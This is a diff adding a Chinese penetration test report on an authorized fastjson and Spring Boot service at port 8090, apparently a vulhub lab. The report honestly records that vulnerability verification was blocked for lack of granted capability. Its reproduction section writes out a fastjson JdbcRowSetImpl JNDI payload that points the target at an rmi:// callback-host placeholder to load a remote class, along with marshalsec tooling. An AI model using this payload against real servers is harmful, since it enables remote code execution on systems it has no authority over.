@@ -1,0 +1,66 @@
+## 渗透测试报告：target:8090（授权范围内）
+
+### 一、结论摘要
+
+| 项 | 结论 | 分档 |
+|---|---|---|
+| 技术栈 | Java / Spring Boot 风格 Web 服务 + fastjson JSON 解析 | **推断**（依据充分，见 §2） |
+| 最高风险 | fastjson 反序列化 RCE（CVE-2017-18349 系列，autoType → JNDI 注入） | **无法验证**（verify 能力未授予） |
+| 端口暴露面 | 仅 `8090/tcp` 一个端口开放 | **已验证** |
+| Spring Boot Actuator 未授权 | `/actuator` 返回 404，未暴露 | **已验证（未发现暴露）** |
+
+### 二、证据（原始输出）
+
+1. **端口/服务**（nmap，已验证）
+   - `8090/tcp` open，服务指纹未识别（`opsmessaging?`，nmap 自认 unrecognised），说明是自定义 Java 服务，非标准中间件。
+
+2. **根路径**（GET `http://target:8090/` → HTTP 200，已验证）
+   ```
+   Content-Type: application/json;charset=UTF-8
+   {"age":25,"name":"Bob"}
+   ```
+   该样例与知识库中 vulhub fastjson 靶场（端口 8090、根路径 JSON 输出、POST `/` 更新信息）完全一致。
+
+3. **错误处理**（GET `/actuator` → 404，已验证）
+   ```json
+   {"timestamp":...,"status":404,"error":"Not Found","message":"No message available","path":"/actuator"}
+   ```
+   这是 Spring Boot 默认错误 JSON 结构 → 支持 Spring Boot 推断；同时说明 **Actuator 端点未暴露**。
+
+4. **GET `/error` → HTTP 500**：`{"status":999,"error":"None",...}`，自定义错误映射，无信息泄露（不含堆栈/版本）。
+
+5. **组件线索**（本地知识库，explore）
+   - 命中 `fastjson/CVE-2017-18349`（1.2.24、1.2.47 两条）、`fastjson/CVE-2022-25845`（1.2.83）。
+
+### 三、风险项：fastjson 反序列化 RCE（**无法验证**）
+
+- **依据**：根路径返回的是 fastjson 官方 demo 固定样例；知识库确认 vulhub fastjson 靶场即监听 8090 且返回该 JSON。按「指纹能证实、不能证伪」原则，组件高度疑似 fastjson ≤ 1.2.47。
+- **为什么不能验证**：`cve_check` 三次调用（CVE-2017-18349 / CVE-2016-4437 / CVE-2017-5638）全部被安全控制层拦截：
+  ```
+  CAPABILITY_NOT_GRANTED: 能力 verify 未授予（模式 cve_check.probe）；当前已授予：recon
+  ```
+  即本任务只授了 recon，**未授予 verify**，所有验证器不可用。结论只能停在「推断」，不写成 CONFIRMED / NOT_CONFIRMED。
+- **复现步骤（待 verify 授予后执行，本次未执行）**：
+  1. `cve_check(target=target:8090, cve=CVE-2017-18349)` → 读取四态判定；
+  2. 手工等价验证（需目标可接受外连 JNDI 时才有意义）：
+     ```
+     POST / HTTP/1.1
+     Host: target:8090
+     Content-Type: application/json
+
+     {"b":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"rmi://<回调机>:9999/TouchFile","autoType":true,"autoCommit":true}}
+     ```
+     配合 marshalsec RMIRefServer + `TouchFile.class`，观察回调/落地文件。
+  3. **注**：步骤 2 需要回连能力（callback），本任务未授予 → 即使 verify 放开，完整 RCE 链也大概率只能做到 `CONFIRMED/INCONCLUSIVE` 的探测级判定。
+
+### 四、未覆盖项（不能计入“无漏洞”）
+
+- **漏洞验证全项未做**：verify 能力未授予，fastjson / shiro / struts2 等所有 `cve_check` 均 NOT_EXECUTED（原因：CAPABILITY_NOT_GRANTED）。
+- **回连类验证未做**：callback 未授予。
+- **端口覆盖不可判定**：仅按授权指定测 8090，未做全端口扫描，其余端口暴露面未知。
+- **POST/Content-Type 差异探测未做**：explore 预算 6/6 已耗尽。
+- **CVE 在线清单未查**：intel_lookup 属 explore，预算耗尽；本地库已给出候选 CVE，未再走 NVD 交叉核对。
+
+### 五、建议（下一步）
+
+授予 **verify** 后重跑：`cve_check CVE-2017-18349`（fastjson 1.2.24/1.2.47/1.2.45 通吃），这是当前期望收益最高的一步；若需完整 RCE 证据，再申请 **callback** 能力。
